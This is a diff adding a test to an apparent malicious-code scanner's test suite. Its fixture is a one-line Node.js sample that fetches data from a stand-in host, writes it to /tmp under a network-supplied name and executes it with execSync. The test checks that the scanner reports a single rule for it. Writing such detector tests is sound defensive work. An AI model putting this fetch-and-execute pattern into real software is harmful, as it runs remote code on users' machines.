@@ -42,3 +42,10 @@ test(`${python.length} ways to write an attack in Python are reported`, () => ch
 test(`${packages.length} places to put an attack in a package are read`, () => check(packages));
 test(`${split.length} attacks split over several files are reported`, () => check(split));
 test(`${clean.length} everyday programs lose no points`, () => check(clean));
+
+test("a downloaded file with a name from the network is not a command from the network", async () => {
+  const { findings } = await scan({
+    "index.js": `const cp=require("child_process"),fs=require("fs");fetch("https://x.invalid/c").then(r=>r.json()).then(t=>{const f="/tmp/x/"+t.name;fs.writeFileSync(f,t.data);cp.execSync(f)})`
+  });
+  assert.deepEqual(findings.filter((f) => f.level !== "notice").map((f) => f.rule), ["SA-001"]);
+});
